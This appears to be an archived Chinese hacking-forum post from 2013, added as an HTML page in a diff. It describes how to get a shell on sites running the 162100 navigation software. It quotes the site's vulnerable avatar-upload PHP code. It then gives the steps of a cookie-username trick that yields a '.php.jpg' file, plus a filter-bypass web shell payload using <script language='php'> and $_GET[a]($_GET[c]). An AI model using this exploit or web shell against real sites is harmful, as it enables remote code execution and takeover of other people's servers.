@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【我爱T00LS】162100导航 GETSHELL</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【我爱T00LS】162100导航 GETSHELL</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2013-09-04 16:40:41
+
+<br>
+
+浏览：4830
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【我爱T00LS】162100导航 GETSHELL</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-04 16:40:41</span>
+<span class="meta_comments"><a href="articles-24131.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">4830</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div id="code0"><pre><code class="php">./inc/require/z_other_face_up.php<br>
+<br>
+$web['img_name_b'] = 'face-'.urlencode($session[0]);//这个是从ｃｏｏｋｉｅ中获取的，为cookie explode |之后的第一个字符<br>
+//gmdate("YmdHis", time() + (floatval($web["time_pos"]) * 3600));<br>
+<br>
+<br>
+//本机上传<br>
+if ($_POST['ptype'] == 1) {<br>
+&nbsp;&nbsp;if ($web['max_file_size'][15] == 0) {<br>
+&nbsp; &nbsp; err('系统设定为禁止上传。');<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;if (is_array($_FILES['purl1']) &amp;&amp; $_FILES['purl1']['size']) {<br>
+&nbsp; &nbsp; @chmod('../../data', 0777);<br>
+&nbsp; &nbsp; if (!file_exists($web['img_up_dir']) &amp;&amp; !@mkdir($web['img_up_dir'], 0777)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;err('图片无法上传，上传目录不存在。');<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $inis = ini_get_all();<br>
+&nbsp; &nbsp; $uploadmax = $inis['upload_max_filesize'];<br>
+&nbsp; &nbsp; if ($_FILES['purl1']['size'] &gt; $web['max_file_size'][15] * 1024) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;err('图片上传不成功！上传的文件请小于'.$web['max_file_size'][15].'KB。');<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if (!preg_match('/\.(jpg|gif|png)$/i', strtolower($_FILES['purl1']['name']), $matches)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;err('图片上传不成功！请选择一个有效的文件：允许的格式有（jpg|gif|png）。');<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if ($fp = @fopen($_FILES['purl1']['tmp_name'], 'rb')) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;$img_contents = @fread($fp, $_FILES['purl1']['size']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;@fclose($fp);<br>
+&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;$img_contents = @file_get_contents($_FILES['purl1']['tmp_name']);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if (preg_match('/&lt;\?php|eval|POST|base64_decode|base64_encode/i', $img_contents, $m_err)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;err('提示！禁止提交。该文件含有禁止的代码'.str_replace('?', '\?', $m_err[0]).'。');<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; @chmod($web['img_up_dir'], 0777);<br>
+&nbsp; &nbsp; if (@move_uploaded_file($_FILES['purl1']['tmp_name'], $web['img_up_dir'].'/'.$web['img_name_b'].'.'.$matches[1])) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; </code></pre></div>测试 我们注册一个用户 然后修改COOKIE 用户名成12345.php 然后上传头像即可<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 测试 /__temp__/face-12345.php.jpg[/img]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 他的过滤太弱智了<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;script language='php'&gt;phpinfo();&lt;/script&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 中间改成 $_GET[a]($_GET[c])就能绕过了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/13090416380168d570e207545d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/13090416380168d570e207545d.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
